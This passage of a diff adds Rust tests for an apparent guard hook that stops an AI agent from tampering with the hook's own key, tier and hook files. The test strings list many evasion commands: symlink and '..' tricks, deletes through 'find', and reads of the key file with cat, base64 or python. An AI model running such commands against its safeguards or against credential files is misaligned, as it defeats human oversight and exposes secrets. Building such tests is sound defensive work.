+            ] {
+                std::os::unix::fs::symlink(target, link).unwrap();
+            }
+            LinkWorld {
+                base,
+                home,
+                data,
+                proj,
+                temp,
+            }
+        }
+
+        fn protected(&self) -> Protected {
+            let home = self.home.to_string_lossy();
+            let data = self.data.to_string_lossy();
+            Protected::new(Some(&home), Some(&data), None).with_session_cwd(&self.proj)
+        }
+    }
+
+    #[cfg(unix)]
+    impl Drop for LinkWorld {
+        fn drop(&mut self) {
+            let _ = std::fs::remove_dir_all(&self.base);
+        }
+    }
+
+    /// A `find` that deletes what its name or path filters match at or above safe-ai-skill's own
+    /// files is refused when a filter could match one of them, at Relaxed and at Off, as `rm` of
+    /// that file is. A filter that cannot match, a find that cannot reach them, a find that deletes
+    /// nothing and one with no such filter say nothing here.
+    #[cfg(unix)]
+    #[test]
+    fn a_find_that_could_delete_own_files_is_refused() {
+        let world = LinkWorld::new("tamper-find");
+        let root = world
+            .home
+            .join(".claude/plugins/cache/stbr/safe-ai-skill/1.3.13");
+        for dir in ["hooks", "bin"] {
+            std::fs::create_dir_all(root.join(dir)).unwrap();
+        }
+        std::fs::write(root.join("hooks/hooks.json"), "{}").unwrap();
+        std::fs::write(root.join("bin/safe-ai-skill"), "#!/bin/sh\n").unwrap();
+        std::fs::create_dir_all(world.home.join("Downloads")).unwrap();
+        std::fs::write(world.home.join("Downloads/x.tmp"), "x").unwrap();
+        let (home, data) = (world.home.to_string_lossy(), world.data.to_string_lossy());
+        let root_text = root.to_string_lossy();
+        let protected = Protected::new(Some(&home), Some(&data), Some(&root_text))
+            .with_session_cwd(&world.proj);
+        let h = world.home.display();
+        let both = |line: &str| {
+            [
+                ("relaxed", decide_bash(line, &protected)),
+                ("off", decide_own_bash(line, &protected)),
+            ]
+        };
+        let mut wrong = Vec::new();
+        for line in [
+            format!("find {h} -name tier.json -delete"),
+            format!("find {h} -name key -delete"),
+            format!("find {h} -name 'tier*' -delete"),
+            format!("find {h} -iname TIER.JSON -delete"),
+            format!("find {h} -type f -name '*.json' -delete"),
+            format!("find -L {h} -name tier.json -print -delete"),
+            "find / -name tier.json -delete 2>/dev/null".to_string(),
+            format!("find {h} -path '*safe-ai-skill*' -delete"),
+            format!("find {h} -name tier.json -exec rm {{}} \\;"),
+            format!("find {h} -name tier.json -execdir rm -f {{}} +"),
+            format!("find {h} -name tier.json -ok rm {{}} \\;"),
+            format!("find {h} -name hooks.json -exec sudo rm {{}} +"),
+            format!("find {h} -name cache -type d -exec rm -rf {{}} +"),
+            format!("find {h} ! -name '*.pyc' -delete"),
+            format!("find {h} -regex '.*\\.pyc' -delete"),
+            format!(
+                "find {}/ddir/ -name tier.json -delete",
+                world.temp.display()
+            ),
+            // A start that is a link, entered: a slash after it.
+            format!("find {}/p/ -name key -delete", world.temp.display()),
+            // A state file that is not there yet counts as one that is.
+            format!("find {h} -name grants.json -delete"),
+            "find \"$SAS_LANE_G_UNSET\" -name tier.json -delete".to_string(),
+            "cd \"$(cat dir.txt)\" && find . -name tier.json -delete".to_string(),
+            "cd \"$SAS_LANE_G_UNSET\"/x && find . -name tier.json -delete".to_string(),
+            // One that reads them, at tier Off too.
+            format!("find {h} -name key -exec cat {{}} \\;"),
+            format!("find {h} -name key | xargs cat"),
+            format!("find {h} -name key -print0 | xargs -0 base64"),
+            // A test value the hook cannot know may be any name.
+            format!("find {h} -name \"$(cat n.txt)\" -delete"),
+            format!("N=$(cat n.txt); find {h} -name \"$N\" -delete"),
+            format!("find {h} -path \"$SAS_LANE_G_UNSET\" -delete"),
+            format!("find {h} -lname \"$(cat n.txt)\" -exec rm {{}} +"),
+        ] {
+            for (at, verdict) in both(&line) {
+                if !matches!(&verdict, Decision::Deny { reason } if reason.contains("find")) {
+                    wrong.push(format!("{at}: {line}: {verdict:?}"));
+                }
+            }
+        }
+        for line in [
+            "find . -name '*.pyc' -delete".to_string(),
+            "find . -name '*.json' -delete".to_string(),
+            format!("find {h}/Downloads -name '*.tmp' -delete"),
+            format!("find {h} -name tier.json"),
+            format!("find {h} -name tier.json -exec ls -l {{}} +"),
+            format!("find {h} -name '*.pyc' -delete"),
+            format!("find {h} -name node_modules -type d -exec rm -rf {{}} +"),
+            format!("find {h} -mindepth 1 -delete"),
+            "find \"$SAS_LANE_G_UNSET\" -name '*.o' -delete".to_string(),
+            // A value the line sets is known.
+            format!("N='*.pyc'; find {h} -name \"$N\" -delete"),
+            // A program that only shows the names.
+            format!("find {h} -name key | xargs echo"),
+            format!("find {h} -name key | xargs -n1 ls -l"),
+            format!("find {h} -name '*.pyc' -exec cat {{}} +"),
+            "find . -name '*.txt' -exec cat {} +".to_string(),
+            format!("find {h} -lname '*.so' -delete"),
+            // find does not enter a start that is a link without -H, -L, -follow or a slash.
+            format!("find {}/p -name key -delete", world.temp.display()),
+        ] {
+            for (at, verdict) in both(&line) {
+                if !matches!(verdict, Decision::Defer) {
+                    wrong.push(format!("{at}: {line}: {verdict:?}"));
+                }
+            }
+        }
+        assert!(wrong.is_empty(), "{wrong:#?}");
+    }
+
+    /// After a `cd` the hook cannot place, a relative path counts by its name where that is
+    /// protected and as in each worst folder, the home, the config dir, the project and `/`: what
+    /// each of those readings gets, at Relaxed and, for safe-ai-skill's own files, at Off. A name
+    /// that is nothing protected stays silent.
+    #[cfg(unix)]
+    #[test]
+    fn a_relative_path_after_an_unknown_cd_is_taken_at_its_worst() {
+        let world = LinkWorld::new("tamper-unknown-cd");
+        let protected = world.protected();
+        let homes = ConfigHomes {
+            home: Some(world.home.clone()),
+            config_dir: Some(world.home.join(".claude")),
+            ..ConfigHomes::default()
+        };
+        let shape = |decision: Decision| match decision {
+            Decision::Deny { .. } => "deny",
+            Decision::Ask { .. } => "ask",
+            _ => "-",
+        };
+        let verdict = |v: Option<Verdict>| shape(v.map_or(Decision::Defer, Decision::from));
+        // The stricter of the tripwire and the write checks, at Relaxed or at Off.
+        let judge = |line: &str, off: bool| {
+            let tripwire = match off {
+                true => shape(decide_own_bash(line, &protected)),
+                false => shape(decide_bash(line, &protected)),
+            };
+            OWN_ONLY.with(|own| own.set(off));
+            let writes = verdict(decide_bash_writes_at(
+                line,
+                &world.proj,
+                &homes,
+                Tier::Relaxed,
+            ));
+            OWN_ONLY.with(|own| own.set(false));
+            ["deny", "ask"]
+                .into_iter()
+                .find(|v| *v == tripwire || *v == writes)
+                .unwrap_or("-")
+        };
+        let h = world.home.display();
+        let mut wrong = Vec::new();
+        for cd in [
+            "cd \"$(cat dir.txt)\" &&",
+            "D=$(cat dir.txt); cd \"$D\" &&",
+            "cd \"$SAS_LANE_G_UNSET\"/x &&",
+        ] {
+            for (rest, spelled) in [
+                ("rm -rf .claude", format!("rm -rf {h}/.claude")),
+                (
+                    "rm -f tier.json",
+                    format!("rm -f {}/tier.json", world.data.display()),
+                ),
+                ("cat key", format!("cat {}/key", world.data.display())),
+                (
+                    "rm -rf .claude/plugins/data",
+                    format!("rm -rf {h}/.claude/plugins/data"),
+                ),
+                (
+                    "echo 'export X=1' >> .zshrc",
+                    format!("echo 'export X=1' >> {h}/.zshrc"),
+                ),
+            ] {
+                let line = format!("{cd} {rest}");
+                for off in [false, true] {
+                    let (got, want) = (judge(&line, off), judge(&spelled, off));
+                    if got != want {
+                        wrong.push(format!("off={off}: `{line}` is {got}, `{spelled}` {want}"));
+                    }
+                }
+            }
+            for rest in [
+                "rm -rf build",
+                "ls -la",
+                "echo x > notes.txt",
+                "cat README.md",
+            ] {
+                let line = format!("{cd} {rest}");
+                for off in [false, true] {
+                    let got = judge(&line, off);
+                    if got != "-" {
+                        wrong.push(format!("off={off}: `{line}` is {got}"));
+                    }
+                }
+            }
+            // At tier Off a wildcard there says nothing.
+            let line = format!("{cd} rm -rf *");
+            if judge(&line, true) != "-" {
+                wrong.push(format!("off=true: `{line}`"));
+            }
+        }
+        // Through a `..` after a part that is not there, it may reach our files.
+        let t = world.temp.display();
+        let line = format!("ln -s ~/sub {t}/q && cd {t}/q/.. && rm -rf *");
+        if judge(&line, true) != "deny" {
+            wrong.push(format!("off=true: `{line}`"));
+        }
+        assert!(wrong.is_empty(), "{wrong:#?}");
+    }
+
+    /// Once the run's lookups are spent, every `..` lands where it is not known, and counts at its
+    /// worst: a file tool's path by the name of its rest, and a folder a command reads or fills
+    /// with all in it as any of safe-ai-skill's own folders. A rest that names nothing protected
+    /// stays silent.
+    #[cfg(unix)]
+    #[test]
+    fn past_the_runs_lookups_an_unplaced_dotdot_counts_at_its_worst() {
+        let world = LinkWorld::new("tamper-spent");
+        let protected = world.protected();
+        let homes = ConfigHomes {
+            home: Some(world.home.clone()),
+            config_dir: Some(world.home.join(".claude")),
+            ..ConfigHomes::default()
+        };
+        let t = world.temp.display();
+        let write = |path: &str| decide_paths(&[path], &world.proj, &protected);
+        let mut wrong = Vec::new();
+        for spent in [false, true] {
+            crate::localfs::spend_run_lookups(spent);
+            let refused = [
+                ("write", write(&format!("{t}/a/../tier.json"))),
+                ("write", write(&format!("{t}/a/../key"))),
+                (
+                    "bash",
+                    decide_bash(&format!("tar -czf {t}/x.tgz {t}/a/.."), &protected),
+                ),
+            ];
+            for (what, verdict) in refused {
+                let denied = matches!(verdict, Decision::Deny { .. });
+                if denied != spent {
+                    wrong.push(format!("spent={spent} {what}: {verdict:?}"));
+                }
+            }
+            let rc = content_guarded(&format!("{t}/a/../.zshrc"), &world.proj);
+            if rc != spent && homes.home.is_some() {
+                wrong.push(format!("spent={spent} rc guarded: {rc}"));
+            }
+            for verdict in [
+                write(&format!("{t}/a/../notes.txt")),
+                decide_bash(&format!("cat {t}/a/../notes.txt"), &protected),
+            ] {
+                if !matches!(verdict, Decision::Defer) {
+                    wrong.push(format!("spent={spent} silent: {verdict:?}"));
+                }
+            }
+        }
+        crate::localfs::spend_run_lookups(false);
+        assert!(wrong.is_empty(), "{wrong:#?}");
+    }
+
+    /// A folder after a `..` that cannot be placed, on a line that could make a link there: a copy
+    /// into it counts by each name it puts there (`cp -r hooks new/..` puts the plugin's `hooks`
+    /// there at worst), and one a command reads or fills with all in it may be one of ours or
+    /// hold one (`tar -czf x.tgz new/..`, `tar -xf a.tar -C new/..`), at Relaxed and at Off.
+    #[cfg(unix)]
+    #[test]
+    fn a_folder_after_an_unplaced_dotdot_counts_by_what_goes_in_or_out() {
+        let world = LinkWorld::new("tamper-unplaced-folder");
+        let root = world
+            .home
+            .join(".claude/plugins/cache/stbr/safe-ai-skill/1.3.13");
+        std::fs::create_dir_all(root.join("hooks")).unwrap();
+        std::fs::write(root.join("hooks/hooks.json"), "{}").unwrap();
+        let (home, data) = (world.home.to_string_lossy(), world.data.to_string_lossy());
+        let root_text = root.to_string_lossy();
+        let protected = Protected::new(Some(&home), Some(&data), Some(&root_text))
+            .with_session_cwd(&world.proj);
+        let both = |line: &str| {
+            [
+                ("relaxed", decide_bash(line, &protected)),
+                ("off", decide_own_bash(line, &protected)),
+            ]
+        };
+        let mut wrong = Vec::new();
+        for line in [
+            "./mk.sh && cp -r hooks new/..",
+            "./mk.sh && cp -t new/.. -r hooks",
+            "./mk.sh && rsync -a src/ new/..",
+            "./mk.sh && tar -xf a.tar -C new/..",
+            "./mk.sh && unzip -d new/.. a.zip",
+            "./mk.sh && tar -czf x.tgz new/..",
+            "./mk.sh && grep -r token new/..",
+            "./mk.sh && cp -r new/.. /tmp/copy",
+            "./mk.sh && tar -czf x.tgz new/../.claude",
+        ] {
+            for (at, verdict) in both(line) {
+                if !matches!(verdict, Decision::Deny { .. }) {
+                    wrong.push(format!("{at}: {line}: {verdict:?}"));
+                }
+            }
+        }
+        for line in [
+            "mkdir -p out && cp -r src out/..",
+            "cp ../*.txt .",
+            "cd build/.. && ls",
+            "./mk.sh && cp -r src new/..",
+            "./mk.sh && tar -czf x.tgz new/../src",
+            "./mk.sh && grep -r token new/../src",
+        ] {
+            for (at, verdict) in both(line) {
+                if !matches!(verdict, Decision::Defer) {
+                    wrong.push(format!("{at}: {line}: {verdict:?}"));
+                }
+            }
+        }
+        assert!(wrong.is_empty(), "{wrong:#?}");
+    }
+
+    /// A rest after a `..` that cannot be placed counts at its worst only where it could name
+    /// something protected: a part of the installed plugin, a folder above it in the plugin cache,
+    /// a state name, the data dir's name. A bare `..` and an ordinary rest stay text, with the
+    /// plugin's root known as in a real session, at Relaxed and at Off.
+    #[cfg(unix)]
+    #[test]
+    fn an_unplaced_rest_counts_only_by_a_protected_name() {
+        let world = LinkWorld::new("tamper-unplaced");
+        let root = world
+            .home
+            .join(".claude/plugins/cache/stbr/safe-ai-skill/1.3.13");
+        std::fs::create_dir_all(root.join("hooks")).unwrap();
+        std::fs::write(root.join("hooks/hooks.json"), "{}").unwrap();
+        // A project with no `build` or `out` folder yet.
+        let fresh = world.base.join("fresh");
+        std::fs::create_dir_all(fresh.join("src")).unwrap();
+        let (home, data) = (world.home.to_string_lossy(), world.data.to_string_lossy());
+        let root_text = root.to_string_lossy();
+        let protected =
+            Protected::new(Some(&home), Some(&data), Some(&root_text)).with_session_cwd(&fresh);
+        let both = |line: &str| {
+            [
+                ("relaxed", decide_bash(line, &protected)),
+                ("off", decide_own_bash(line, &protected)),
+            ]
+        };
+        let mut wrong = Vec::new();
+        for line in [
+            "mkdir -p build && cd build && cmake .. && make",
+            "mkdir -p out && cd out && ../configure --prefix=/usr/local",
+            "mkdir -p build && cd build && cmake -S .. -B .",
+            "mkdir -p build && cd build && cp ../src/main.rs .",
+            "mkdir -p build && cd -P build && cd .. && ls",
+            "mkdir -p build && cd build && cp ../*.txt .",
+            "mkdir -p build && cd build && ../bootstrap.sh && cp ../binary ../policy.md .",
+        ] {
+            for (at, verdict) in both(line) {
+                if !matches!(verdict, Decision::Defer) {
+                    wrong.push(format!("{at}: {line}: {verdict:?}"));
+                }
+            }
+        }
+        let (t, h) = (world.temp.display(), world.home.display());
+        for line in [
+            format!("ln -s {h}/x {t}/m && echo '{{}}' > {t}/m/../hooks/hooks.json"),
+            format!("ln -s {h}/x {t}/m && cp {t}/a/key {t}/m/../bin/safe-ai-skill"),
+            format!("ln -s {h}/x {t}/m && echo '{{}}' > {t}/m/../h*/hooks.json"),
+            format!("ln -s {h}/x {t}/m && echo '{{}}' > {t}/m/../1.3.13/hooks/hooks.json"),
+            format!("ln -s {h}/x {t}/m && rm -rf {t}/m/../safe-ai-skill"),
+            format!("ln -s {h}/x {t}/m && echo '{{}}' > {t}/m/../tier.json"),
+            format!("ln -s {h}/x {t}/m && cat {t}/m/../s*/key"),
+            format!("ln -s {h}/x {t}/m && cat {t}/m/../key"),
+        ] {
+            for (at, verdict) in both(&line) {
+                if !matches!(verdict, Decision::Deny { .. }) {
+                    wrong.push(format!("{at}: {line}: {verdict:?}"));
+                }
+            }
+        }
+        assert!(wrong.is_empty(), "{wrong:#?}");
+    }
+
+    /// A link with no `..` after it is followed too, for a word whose last part could name
+    /// protected state, that holds a pattern, or that a recursive reader or an archiver takes
+    /// whole: `$TMPDIR/p/s*/key`, with `p` a link to the plugins' data folder, is the data dir's
+    /// key. At tier Off each line gets what its target spelled out gets. Another word costs no
+    /// lookup.
+    #[cfg(unix)]
+    #[test]
+    fn protected_state_through_a_link_without_dotdot_is_denied() {
+        let world = LinkWorld::new("tamper-nodots");
+        let protected = world.protected();
+        let (t, d) = (world.temp.display(), world.data.display());
+        let rows = [
+            (format!("cat {t}/p/s*/key"), format!("cat {d}/key")),
+            (
+                format!("printf '%s' '{{}}' > {t}/p/s*/tier.json"),
+                format!("printf '%s' '{{}}' > {d}/tier.json"),
+            ),
+            (format!("rm -rf {t}/dlink/*"), format!("rm -rf {d}/sub/*")),
+            (format!("cat {t}/ddir/key"), format!("cat {d}/key")),
+            (
+                format!("echo '{{}}' > {t}/ddir/tier.json"),
+                format!("echo '{{}}' > {d}/tier.json"),
+            ),
+            (
+                format!("cp {t}/ddir/key {t}/a/k"),
+                format!("cp {d}/key {t}/a/k"),
+            ),
+            (
+                format!("base64 < {t}/ddir/key"),
+                format!("base64 < {d}/key"),
+            ),
+            (format!("cd {t}/p && cat s*/key"), format!("cat {d}/key")),
+            (format!("cd {t}/ddir && cat key"), format!("cat {d}/key")),
+            (format!("rm -rf {t}/ddir/*"), format!("rm -rf {d}/*")),
+            (
+                format!("cat {t}/ddir/tier.json.tmp"),
+                format!("cat {d}/tier.json.tmp"),
+            ),
+            // A folder read whole through a link.
+            (
+                format!("tar czf {t}/a/d.tgz -C {t}/ddir ."),
+                format!("tar czf {t}/a/d.tgz -C {d} ."),
+            ),
+            (format!("grep -r . {t}/ddir"), format!("grep -r . {d}")),
+            (
+                format!("zip -r {t}/a/d.zip {t}/ddir"),
+                format!("zip -r {t}/a/d.zip {d}"),
+            ),
+            (
+                format!("cp -r {t}/ddir {t}/a/copy"),
+                format!("cp -r {d} {t}/a/copy"),
+            ),
+            // find enters a start link with a slash after it.
+            (
+                format!("find {t}/ddir/ -name key -exec cat {{}} +"),
+                format!("find {d} -name key -exec cat {{}} +"),
+            ),
+            // A folder written into whole through a link.
+            (format!("cp {t}/a/k {t}/ddir/"), format!("cp {t}/a/k {d}/")),
+            (format!("mv {t}/a/k {t}/ddir/"), format!("mv {t}/a/k {d}/")),
+            (
+                format!("rsync -a {t}/a/ {t}/ddir/"),
+                format!("rsync -a {t}/a/ {d}/"),
+            ),
+            (
+                format!("tar -xf {t}/a/x.tar -C {t}/ddir"),
+                format!("tar -xf {t}/a/x.tar -C {d}"),
+            ),
+            // The last part quoted, escaped, held in a variable or not spelled at all.
+            (format!("cat {t}/ddir/\"key\""), format!("cat {d}/key")),
+            (format!("cat {t}/ddir/k\\ey"), format!("cat {d}/key")),
+            (format!("cat {t}/ddir/k''ey"), format!("cat {d}/key")),
+            (format!("F=key; cat {t}/ddir/$F"), format!("cat {d}/key")),
+            (
+                format!("cat {t}/ddir/$(echo key)"),
+                format!("cat {d}/$(echo key)"),
+            ),
+            (
+                format!("tee {t}/ddir/\"tier.json\" < /dev/null"),
+                format!("tee {d}/tier.json < /dev/null"),
+            ),
+            // Other spellings: a bare redirect, a `name=value` word, typed code, a folder's `/`.
+            (format!("> {t}/ddir/tier.json"), format!("> {d}/tier.json")),
+            (
+                format!("dd if={t}/ddir/key of=/dev/stdout"),
+                format!("dd if={d}/key of=/dev/stdout"),
+            ),
+            (
+                format!("python3 -c \"print(open('{t}/ddir/key','rb').read())\""),
+                format!("python3 -c \"print(open('{d}/key','rb').read())\""),
+            ),
+            (format!("rm -rf {t}/ddir/"), format!("rm -rf {d}/")),
+            // A write of any name into the data dir through a link.
+            (
+                format!("echo x > {t}/ddir/newfile"),
+                format!("echo x > {d}/newfile"),
+            ),
+            (
+                format!("tee {t}/ddir/newfile < /dev/null"),
+                format!("tee {d}/newfile < /dev/null"),
+            ),
+            (
+                format!("dd if=/dev/zero of={t}/ddir/newfile count=1"),
+                format!("dd if=/dev/zero of={d}/newfile count=1"),
+            ),
+            (
+                format!("install -m 644 {t}/a/key {t}/ddir/newfile"),
+                format!("install -m 644 {t}/a/key {d}/newfile"),
+            ),
+            (
+                format!("cp -t{t}/ddir {t}/a/key"),
+                format!("cp -t{d} {t}/a/key"),
+            ),
+            (
+                format!("cd {t}/ddir && tar -xf {t}/a/x.tar"),
+                format!("cd {d} && tar -xf {t}/a/x.tar"),
+            ),
+        ];
+        let shape = |decision: &Decision| match decision {
+            Decision::Deny { .. } => "deny",
+            Decision::Ask { .. } => "ask",
+            _ => "-",
+        };
+        let mut wrong = Vec::new();
+        for (line, target) in &rows {
+            let verdict = decide_bash(line, &protected);
+            if !matches!(&verdict, Decision::Deny { reason } if reason.contains("tamper tripwire"))
+            {
+                wrong.push(format!("{line}: {verdict:?}"));
+            }
+            let off = shape(&decide_own_bash(line, &protected));
+            let spelled = shape(&decide_own_bash(target, &protected));
+            if off != spelled {
+                wrong.push(format!("Off: {line}: {off}, spelled out: {spelled}"));
+            }
+        }
+        for line in [
+            "cat src/main.rs".to_string(),
+            "cat src/\"main.rs\"".to_string(),
+            "cat src/*.rs".to_string(),
+            "cat vendor/*.js".to_string(),
+            format!("cat {t}/a/key"),
+            format!("cat {t}/a/*"),
+            format!("ls {t}/p/"),
+            format!("cat {t}/h/.zshrc"),
+            "npm install".to_string(),
+            format!("grep -r . {t}/a"),
+            "grep -r TODO src".to_string(),
+            "tar czf src.tgz src".to_string(),
+            "rsync -a build/ out/".to_string(),
+            format!("cp x {t}/a/key"),
+            "rm -rf build/".to_string(),
+            "cat \"$SAS_LANE_G_UNSET\"/output.log".to_string(),
+            format!("ln -s {t}/a {t}/q && cat {t}/q/*.js"),
+            // Writes of ordinary names in ordinary folders, through a link or not.
+            format!("echo x > {t}/a/newfile"),
+            format!("tee {t}/a/out.txt < /dev/null"),
+            format!("dd if=/dev/zero of={t}/a/f count=1"),
+            format!("cp -t{t}/a {t}/a/key"),
+            "echo x > notes.txt 2>/dev/null".to_string(),
+            "cd build && tar -xf ../x.tar".to_string(),
+            "f=$(git rev-parse --short HEAD); echo \"$f\"".to_string(),
+            "ls ~/\"Documents\"".to_string(),
+        ] {
+            let verdict = decide_bash(&line, &protected);
+            if verdict != Decision::Defer {
+                wrong.push(format!("{line}: {verdict:?}"));
+            }
+            // At tier Off too: ordinary patterns, and a project link to an ordinary folder.
+            let off = decide_own_bash(&line, &protected);
+            if off != Decision::Defer {
+                wrong.push(format!("Off: {line}: {off:?}"));
+            }
+        }
+        // A name the hook cannot know stands for any name, at tier Off too where its folder holds
+        // safe-ai-skill's own files by name.
+        for line in [
+            "d=$(printf safe-ai-skill-st; printf br); cat ~/.claude/plugins/data/$d/key",
+            "cat ~/.claude/plugins/data/$SAS_LANE_G_UNSET/tier.json",
+        ] {
+            for (tier, verdict) in [
+                ("", decide_bash(line, &protected)),
+                ("Off: ", decide_own_bash(line, &protected)),
+            ] {
+                if !matches!(&verdict, Decision::Deny { reason } if reason.contains("own files") || reason.contains("tamper tripwire"))
+                {
+                    wrong.push(format!("{tier}{line}: {verdict:?}"));
+                }
+            }
+        }
+        std::os::unix::fs::symlink(world.temp.join("a"), world.temp.join("alink")).unwrap();
+        for line in [
+            // Through a link the line makes or re-points, taken at its worst; not at tier Off,
+            // which follows links that are there and a `..`.
+            "ln -s ~/.claude/plugins/data \"$PWD\"/q && cat \"$PWD\"/q/s*/key".to_string(),
+            format!("ln -sfn ~/.claude/plugins/data {t}/alink && cat {t}/alink/s*/key"),
+            format!("tar -xf {t}/a/x.tar -C {t} && cat {t}/new/key"),
+            format!("git clone https://example.org/r.git {t}/r && cat {t}/r/x/key"),
+        ] {
+            let verdict = decide_bash(&line, &protected);
+            if !matches!(&verdict, Decision::Deny { reason } if reason.contains("tamper tripwire"))
+            {
+                wrong.push(format!("{line}: {verdict:?}"));
+            }
+            let off = decide_own_bash(&line, &protected);
+            if off != Decision::Defer {
+                wrong.push(format!("Off: {line}: {off:?}"));
+            }
+        }
+        // What follows a made part that names nothing protected stays silent.
+        for line in [
+            format!("ln -sfn {t}/a {t}/alink && cat {t}/alink/notes.txt"),
+            format!("tar -xf {t}/a/x.tar -C {t} && cat {t}/new/notes.txt"),
+            format!("ln -s ~ {t}/q && cat {t}/other/key"),
+        ] {
+            let verdict = decide_bash(&line, &protected);
+            if verdict != Decision::Defer {
+                wrong.push(format!("{line}: {verdict:?}"));
+            }
+        }
+        assert!(wrong.is_empty(), "wrong:\n{}", wrong.join("\n"));
+        let lookups = || secretpath::RESOLVED.with(std::cell::Cell::get);
+        let before = lookups();
+        for line in [
+            "cat src/main.rs".to_string(),
+            format!("ls {t}/p"),
+            format!("cat {t}/h/.zshrc"),
+        ] {
+            assert_eq!(decide_bash(&line, &protected), Decision::Defer, "{line}");
+        }
+        assert_eq!(
+            lookups(),
+            before,
+            "a word that names no protected state was looked up"
+        );
+    }
+
+    /// Names the hook cannot know lead to a project's state only where a part of
+    /// `.safe-ai-skill/<state>` is spelled out: `repos/$A/$B/releases/latest` reads no state file,
+    /// where `.safe-ai-skill/$A`, `"$A"/tier.json` and the home's `.s$A/tier.json` stay refused.
+    #[test]
+    fn any_names_lead_to_project_state_only_through_a_part_spelled_out() {
+        let protected = protected().with_session_cwd(Path::new("/work/proj"));
+        let mut wrong = Vec::new();
+        for line in [
+            "gh api \"repos/$SAS_LANE_G_U1/$SAS_LANE_G_U2/releases/latest\"",
+            "curl -s \"https://example.org/$SAS_LANE_G_U1/$SAS_LANE_G_U2\"",
+            "cat \"$SAS_LANE_G_U1/$SAS_LANE_G_U2\"",
+        ] {
+            let verdict = decide_bash(line, &protected);
+            if verdict != Decision::Defer {
+                wrong.push(format!("{line}: {verdict:?}"));
+            }
+        }
+        for line in [
+            "cat .safe-ai-skill/$SAS_LANE_G_U1",
+            "cat \"$SAS_LANE_G_U1\"/tier.json",
+            "rm -f \"$SAS_LANE_G_U1\"/.safe-ai-skill/tier.json",
+            "cat /home/u/.s$SAS_LANE_G_U1/tier.json",
+            "cat .s$SAS_LANE_G_U1/$SAS_LANE_G_U2",
+        ] {
+            let verdict = decide_bash(line, &protected);
+            if !matches!(verdict, Decision::Deny { .. }) {
+                wrong.push(format!("{line}: {verdict:?}"));
+            }
+        }
+        assert!(wrong.is_empty(), "\n{}", wrong.join("\n"));
+    }
+
+    /// At tier Off a `..` after a folder that is not there is taken at its worst only where
+    /// something earlier on the line could make that folder (narrowing 171): a `cd` into one
+    /// nothing before it could make fails, and the line stays where it was. Lines that may run
+    /// their commands out of order (a function, a loop, a job in the background, a maker in a pipe)
+    /// keep that reading, and so does every tier above Off.
+    #[cfg(unix)]
+    #[test]
+    fn at_off_a_dotdot_after_a_missing_folder_counts_only_after_what_could_make_it() {
+        let world = LinkWorld::new("tamper-305");
+        let (home, data) = (world.home.to_string_lossy(), world.data.to_string_lossy());
+        let protected = Protected::new(Some(&home), Some(&data), None)
+            .with_session_cwd(&world.proj.join("src"));
+        let t = world.temp.display();
+        let mut wrong = Vec::new();
+        for line in [
+            "cd gone && x; grep -rn foo ..".to_string(),
+            format!("cd gone; ./mk.sh; tar -czf {t}/x.tgz .."),
+            "grep -rn foo gone/..; ./mk.sh".to_string(),
+        ] {
+            let verdict = decide_own_bash(&line, &protected);
+            if verdict != Decision::Defer {
+                wrong.push(format!("Off, want Defer: {line}: {verdict:?}"));
+            }
+        }
+        let relaxed = decide_bash("cd gone && x; grep -rn foo ..", &protected);
+        if !matches!(relaxed, Decision::Deny { .. }) {
+            wrong.push(format!(
+                "Relaxed, want Deny: cd gone && x; grep -rn foo ..: {relaxed:?}"
+            ));
+        }
+        for line in [
+            "./mk.sh; cd gone && grep -rn foo ..".to_string(),
+            "x; grep -rn foo gone/..".to_string(),
+            format!("ln -sfn {home}/sub {t}/tl && rm -rf {t}/tl/../*"),
+            "cd gone && grep -rn foo ..; f() { ./mk.sh; }".to_string(),
+            "cd gone && grep -rn foo ..; while false; do ./mk.sh; done".to_string(),
+            "cd gone && grep -rn foo .. & ./mk.sh".to_string(),
+            "cd gone && grep -rn foo .. | ./mk.sh".to_string(),
+        ] {
+            let verdict = decide_own_bash(&line, &protected);
+            if !matches!(verdict, Decision::Deny { .. }) {
+                wrong.push(format!("Off, want Deny: {line}: {verdict:?}"));
+            }
+        }
+        assert!(wrong.is_empty(), "\n{}", wrong.join("\n"));
+    }
+
+    /// At tier Off a `..` after a link that is there but that the line points elsewhere first is
+    /// taken at its worst when the rest could reach our files, as one after a part that is not
+    /// there: where the link leads now says nothing of where it leads then. Only after a command
+    /// that could make it, and a rest that names nothing of ours stays silent.
+    #[cfg(unix)]
+    #[test]
+    fn at_off_a_dotdot_after_a_link_the_line_points_elsewhere_is_taken_at_its_worst() {
+        let world = LinkWorld::new("tamper-216");
+        std::os::unix::fs::symlink(world.temp.join("a"), world.temp.join("tl")).unwrap();
+        let protected = world.protected();
+        let (home, t) = (world.home.display(), world.temp.display());
+        let mut wrong = Vec::new();
+        for line in [
+            format!("ln -sfn {home}/sub {t}/tl && rm -rf {t}/tl/../*"),
+            format!("ln -sfn {home}/sub {t}/tl; rm -rf {t}/tl/../*"),
+        ] {
+            let verdict = decide_own_bash(&line, &protected);
+            if !matches!(verdict, Decision::Deny { .. }) {
+                wrong.push(format!("Off, want Deny: {line}: {verdict:?}"));
+            }
+        }
+        for line in [
+            format!("ln -sfn {home}/sub {t}/tl && rm -f {t}/tl/../notes.txt"),
+            format!("rm -rf {t}/tl/../*; ln -sfn {home}/sub {t}/tl"),
+            format!("rm -rf {t}/tl/../*"),
+        ] {
+            let verdict = decide_own_bash(&line, &protected);
+            if verdict != Decision::Defer {
+                wrong.push(format!("Off, want Defer: {line}: {verdict:?}"));
+            }
+        }
+        assert!(wrong.is_empty(), "\n{}", wrong.join("\n"));
+    }
+
+    /// A line with more words to read through their links than can be looked up is too complex:
+    /// it asks, and one with a protected word among them still denies.
+    #[test]
+    fn too_many_words_through_links_ask() {
+        let protected = protected().with_session_cwd(Path::new("/work/proj"));
+        let many = format!("cat {}", "x/key ".repeat(1100));
+        assert!(
+            matches!(decide_bash(&many, &protected), Decision::Ask { .. }),
+            "{many}"
+        );
+        let denied = format!("{many} /srv/sas-data/key");
+        assert!(matches!(
+            decide_bash(&denied, &protected),
+            Decision::Deny { .. }
+        ));
+    }
+
+    /// A shell startup file written through a link is judged as the file it is:
+    /// `>> $TMPDIR/h/.zshrc`, with `h` a link to the home, as `>> ~/.zshrc`, at every tier. With
+    /// `HOME` spelled through a link, a file tool's `~/link/../.zshrc` where the system takes it is
+    /// the home's too. At tier Off, where only safe-ai-skill's own folders count, it stays open.
+    #[cfg(unix)]
+    #[test]
+    fn a_startup_file_written_through_a_link_is_judged_as_the_file() {
+        let world = LinkWorld::new("tamper-rc-links");
+        let (t, h) = (world.temp.display(), world.home.display());
